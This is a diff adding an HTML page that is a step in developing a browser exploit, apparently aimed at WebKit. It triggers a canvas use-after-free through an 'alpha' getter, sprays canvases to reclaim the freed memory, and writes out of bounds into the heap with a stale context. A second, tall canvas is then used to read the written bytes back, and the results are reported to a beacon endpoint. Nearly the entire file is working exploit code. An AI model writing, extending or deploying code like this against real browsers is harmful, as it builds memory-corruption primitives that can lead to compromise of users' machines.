@@ -1,0 +1,137 @@
+<!--
+  p821b v1 — far-read via a SECOND tall canvas (the heap-slab overlap test)
+
+  p821 measured: stale (48x1) OOB write survives at y=4096/16384/65536
+  — far beyond its own 48x1 declared backing. The write lands SOMEWHERE
+  in the heap. Question: is that "somewhere" readable via a second
+  canvas's declared backing? If the canvas backing allocator reuses
+  the same slab for large allocations, a TALL canvas declared AFTER
+  the far-write may overlap those bytes — and its getImageData gives
+  us the read-back channel.
+
+  p821b plan (safe: no crash expected; reads are within declared rows):
+    R1: fresh tall canvas T = 48 x 70000 (12.6MB declared) allocated
+        AFTER the far writes — if its backing slab overlaps the far
+        write region, some rows of T show our written pattern.
+    R2: fingerprint scan: read T rows at the exact far-write offsets
+        (y=4096, 16384, 65536) — check the pattern bytes.
+    R3: negative control: also read neighboring rows (far±1) — if the
+        pattern shows only at the exact rows, the map is exact; if the
+        whole neighborhood is filled, the allocator zeroed/filled a slab.
+
+  NOTE: allocating T may FAIL if the WebProcess caps canvas backing at
+  some size; in that case the beacon says ALLOC-FAIL and we retry with
+  a smaller height.
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>p821b v1 - far-read via second tall canvas</title></head>
+<body><pre id="out">p821b v1</pre>
+<script>
+'use strict';
+var O=document.getElementById('out');
+function say(s){O.textContent+='\n'+s;}
+var _imgs=[];for(var i=0;i<300;i++)_imgs.push(new Image());
+var _ix=0;
+function bk(tag,d){
+  var msg='P821B-'+tag+': '+String(d).slice(0,900);
+  say(msg);
+  try{_imgs[_ix++%300].src='/beacon?m='+encodeURIComponent(msg)+'&t='+Date.now();}catch(e){}
+}
+bk('BOOT','p821b v1 start');
+
+var _b8=new ArrayBuffer(8),_f64=new Float64Array(_b8),_u32=new Uint32Array(_b8);
+function i2f(lo,hi){_u32[0]=lo>>>0;_u32[1]=hi>>>0;return _f64[0];}
+function hexBytes(id,n){ var s=''; var m=Math.min(n*4, id.data.length); for (var j=0;j<m;j++) s += ('0'+id.data[j].toString(16)).slice(-2); return s; }
+
+function triggerCanvasUAF(w,h){
+  var c=document.createElement('canvas');
+  c.width=w;c.height=h;
+  var stale=null;
+  var opts={};
+  Object.defineProperty(opts,'alpha',{get:function(){ stale=c.getContext('2d'); return true; }});
+  c.getContext('bitmaprenderer',opts);
+  return {staleCtx:stale, canvas:c};
+}
+
+function main(){
+  var uaf=triggerCanvasUAF(48,1);
+  var staleCtx=uaf.staleCtx;
+  if(!staleCtx){bk('FAIL','no-stale');return;}
+  var sprayCtxs=[];
+  for(var i=0;i<300;i++){
+    var sc=document.createElement('canvas');
+    sc.width=48;sc.height=1;
+    var sctx=sc.getContext('2d');
+    sctx.lineWidth=9999.99;
+    sprayCtxs.push({canvas:sc,ctx:sctx});
+  }
+  var lw1;try{lw1=staleCtx.lineWidth;}catch(e){lw1=-1;}
+  if(Math.abs(lw1-9999.99)>=0.01){bk('FAIL','no-reclaim lw='+lw1);return;}
+  for(var i2=0;i2<sprayCtxs.length;i2++) sprayCtxs[i2].ctx.lineWidth=1000+i2;
+  var lw2;try{lw2=staleCtx.lineWidth;}catch(e){lw2=-1;}
+  var aliasIdx=Math.round(lw2)-1000;
+  if(!(aliasIdx>=0&&aliasIdx<sprayCtxs.length)){bk('FAIL','no-alias lw2='+lw2);return;}
+  var alias=sprayCtxs[aliasIdx].ctx;
+  var aliasCanvas=sprayCtxs[aliasIdx].canvas;
+  bk('S1-OK','aliasIdx='+aliasIdx);
+
+  /* W: far writes via the stale ctx — 3 unique row patterns */
+  var FAR = [4096, 16384, 65536];
+  var COLORS = ['rgb(16,32,64)','rgb(32,64,128)','rgb(64,128,255)'];
+  var EXP    = ['102040ff', '204080ff', '4080ffff'];  // rrggbbaa expected
+  try{
+    var stamp=document.createElement('canvas'); stamp.width=4; stamp.height=1;
+    var sx=stamp.getContext('2d');
+    for (var fi=0; fi<FAR.length; fi++){
+      sx.fillStyle = COLORS[fi];
+      sx.fillRect(0,0,4,1);
+      var id = sx.getImageData(0,0,4,1);
+      try{
+        staleCtx.putImageData(id, 0, FAR[fi]);
+        bk('W','far y='+FAR[fi]+' written ok');
+      }catch(e){ bk('W-ERR','y='+FAR[fi]+' threw: '+e.message); }
+    }
+  }catch(e){bk('W-ERR', e.message);}
+
+  /* R1: allocate the TALL canvas AFTER the writes — 48 x 70000 = 12.6MB */
+  var T=null, Tctx=null;
+  try{
+    T = document.createElement('canvas');
+    T.width = 48; T.height = 70000;
+    Tctx = T.getContext('2d');
+    bk('R1','tall canvas 48x70000 allocated');
+  }catch(e){ bk('R1-FAIL','alloc threw: '+e.message); }
+
+  /* R2: read the far rows from the tall canvas — if the far writes
+     landed inside this canvas's slab, the pattern shows. */
+  if (Tctx){
+    try{
+      for (var ri=0; ri<FAR.length; ri++){
+        var yFar = FAR[ri];
+        if (yFar >= 70000) { bk('R2','row '+yFar+' beyond tall canvas height'); continue; }
+        var idr = Tctx.getImageData(0, yFar, 1, 1);
+        var got = hexBytes(idr, 1);
+        bk('R2','tall-row '+yFar+' = '+got+' (expected '+EXP[ri]+')');
+      }
+    }catch(e){ bk('R2-ERR', e.message); }
+
+    /* R3: negative control — neighboring rows (±1, ±64) */
+    try{
+      var yFar = FAR[1];  // 16384
+      var rows = [yFar-1, yFar+1, yFar-64, yFar+64];
+      for (var ri2=0; ri2<rows.length; ri2++){
+        var yy = rows[ri2];
+        if (yy < 0 || yy >= 70000) continue;
+        var idr2 = Tctx.getImageData(0, yy, 1, 1);
+        bk('R3','tall-row '+yy+' = '+hexBytes(idr2,1));
+      }
+    }catch(e){ bk('R3-ERR', e.message); }
+  }
+
+  bk('DONE','p821b v1 complete');
+}
+setTimeout(main, 300);
+</script>
+</body>
+</html>
